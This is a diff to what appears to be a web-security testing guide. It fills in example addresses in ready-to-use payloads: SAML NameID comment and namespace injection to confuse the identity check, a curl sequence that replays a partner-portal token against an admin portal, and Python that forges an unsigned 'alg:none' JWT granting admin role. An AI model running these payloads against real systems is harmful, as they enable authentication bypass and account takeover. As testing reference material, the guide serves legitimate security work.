@@ -198,20 +198,20 @@ print(base64.b64encode(stripped.encode()).decode())
 **SAML XML comment injection (username confusion):**
 ```xml
 <!-- Original NameID -->
-<NameID><EMAIL-REDACTED></NameID>
+<NameID>attacker@evil.com</NameID>
 
 <!-- Injected to confuse parser -->
-<NameID><EMAIL-REDACTED><!----><EMAIL-REDACTED></NameID>
+<NameID>attacker@evil.com<!---->.victim@company.com</NameID>
 
 <!-- Or namespace confusion -->
-<NameID xmlns:evil="http://evil.com"><EMAIL-REDACTED></NameID>
+<NameID xmlns:evil="http://evil.com">victim@company.com</NameID>
 ```
 
 **Partner/cross-portal token reuse test:**
 ```bash
 # Get token from partner portal
 TOKEN=$(curl --max-time 30 --connect-timeout 10 -s -X POST https://partners.target.com/login \
-  -d 'email=<EMAIL-REDACTED>&password=pass' \
+  -d 'email=attacker@test.com&password=pass' \
   -c cookies.txt | grep -o 'token=[^;]*')
 
 # Replay against admin portal
@@ -225,7 +225,7 @@ curl --max-time 30 --connect-timeout 10 -s https://admin.target.com/dashboard \
 import base64, json
 
 header = base64.b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).decode().rstrip('=')
-payload = base64.b64encode(json.dumps({"user_id":1,"role":"admin","email":"<EMAIL-REDACTED>"}).encode()).decode().rstrip('=')
+payload = base64.b64encode(json.dumps({"user_id":1,"role":"admin","email":"victim@company.com"}).encode()).decode().rstrip('=')
 token = f"{header}.{payload}."
 print(token)
 ```
